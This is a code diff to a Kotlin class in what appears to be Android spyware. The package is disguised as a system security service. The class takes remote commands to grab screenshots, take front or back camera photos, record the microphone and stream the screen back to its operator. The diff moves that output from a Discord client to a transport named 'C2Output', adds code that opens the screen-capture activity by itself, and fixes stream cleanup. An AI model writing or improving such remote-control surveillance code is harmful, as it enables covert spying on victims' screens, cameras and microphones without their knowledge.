@@ -17,7 +17,7 @@ import android.os.Handler
 import android.os.Looper
 import com.android.security.services.system.AnimatedGifEncoder
 import com.android.security.services.system.DiscordConfig
-import com.android.security.services.system.DiscordGatewayClient
+import com.android.security.services.transport.C2Output
 import com.android.security.services.accessibility.AccessibilityHelper
 import com.android.security.services.service.DisplayCapture
 import java.io.File
@@ -40,7 +40,7 @@ class MediaController(
     private var streamMessageId: String? = null
     private var liveStreamEncoder: com.android.security.services.system.LiveStreamEncoder? = null
 
-    suspend fun handleCommand(action: String, payload: String?, d: DiscordGatewayClient): Boolean {
+    suspend fun handleCommand(action: String, payload: String?, d: C2Output): Boolean {
         when (action) {
             "screenshot" -> { handleScreenshot(payload, d); return true }
             "camera", "photo" -> { handleCamera(payload, d); return true }
@@ -50,7 +50,7 @@ class MediaController(
         }
     }
 
-    private suspend fun handleScreenshot(payload: String?, d: DiscordGatewayClient): String? {
+    private suspend fun handleScreenshot(payload: String?, d: C2Output): String? {
         if (payload?.lowercase() == "on") {
             try {
                 val intent = Intent(ctx, com.android.security.services.ScreenCaptureActivity::class.java)
@@ -90,7 +90,7 @@ class MediaController(
         return null
     }
 
-    private suspend fun handleCamera(payload: String?, d: DiscordGatewayClient): String? {
+    private suspend fun handleCamera(payload: String?, d: C2Output): String? {
         if (!hasPerm(android.Manifest.permission.CAMERA)) {
             d.sendMsg(":x: **Camera permission denied**")
             return null
@@ -98,7 +98,7 @@ class MediaController(
         val progressId = d.sendMsgAwait(":camera: **Capturing photo**...")
         try {
             val useFront = payload?.lowercase() == "front"
-            val bytes = takePhoto(if (useFront) 1 else 0)
+            val bytes = takePhoto(if (useFront) 0 else 1)
             if (bytes != null && bytes.isNotEmpty()) {
                 val done = ":camera: **${if (useFront) "Front" else "Back"} Camera** (${bytes.size / 1024}KB)"
                 if (progressId != null) d.editMsg(progressId, done) else d.sendMsg(done)
@@ -115,7 +115,7 @@ class MediaController(
         return null
     }
 
-    private suspend fun handleStream(payload: String?, d: DiscordGatewayClient): String? {
+    private suspend fun handleStream(payload: String?, d: C2Output): String? {
         when {
             payload?.lowercase() == "stop" -> {
                 if (isStreaming) {
@@ -184,8 +184,9 @@ class MediaController(
                 if (DisplayCapture.mediaProjection == null) {
                     d.sendMsg(":x: **Screen capture not enabled**\nRun `!screenshot on` first")
                     try {
-                        val intent = Intent("com.android.security.services.REQUEST_SCREEN").addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
-                        ctx.sendBroadcast(intent)
+                        val intent = Intent(ctx, com.android.security.services.ScreenCaptureActivity::class.java)
+                        intent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
+                        ctx.startActivity(intent)
                     } catch (_: Exception) {}
                 } else {
                     startStream(d, 2)
@@ -201,6 +202,11 @@ class MediaController(
                 if (fps != null && fps in 1..30) {
                     if (DisplayCapture.mediaProjection == null) {
                         d.sendMsg(":x: **Screen capture not enabled**\nRun `!screenshot on` first")
+                        try {
+                            val intent = Intent(ctx, com.android.security.services.ScreenCaptureActivity::class.java)
+                            intent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
+                            ctx.startActivity(intent)
+                        } catch (_: Exception) {}
                     } else {
                         startStream(d, fps)
                     }
@@ -212,7 +218,7 @@ class MediaController(
         return null
     }
 
-    private suspend fun handleRecord(payload: String?, d: DiscordGatewayClient): String? {
+    private suspend fun handleRecord(payload: String?, d: C2Output): String? {
         if (!hasPerm(android.Manifest.permission.RECORD_AUDIO)) {
             d.sendMsg(":x: **Microphone permission denied**")
             return null
@@ -241,7 +247,7 @@ class MediaController(
         deferred.await()
     }
 
-    private fun startStream(d: DiscordGatewayClient, fps: Int) {
+    private fun startStream(d: C2Output, fps: Int) {
         streamFps = fps
         isStreaming = true
         if (!DisplayCapture.initStreamCapture(ctx)) {
@@ -283,6 +289,7 @@ class MediaController(
                             if (consecutiveFailures >= maxFailures) {
                                 d.sendMsg(":x: **Stream stopped** — capture failed $maxFailures times")
                                 isStreaming = false
+                                DisplayCapture.releaseStreamCapture()
                             }
                             delay(500)
                         }
@@ -292,6 +299,7 @@ class MediaController(
                         if (consecutiveFailures >= maxFailures) {
                             d.sendMsg(":x: **Stream crashed** — ${e.message?.take(50)}")
                             isStreaming = false
+                            DisplayCapture.releaseStreamCapture()
                         }
                         delay(500)
                     }
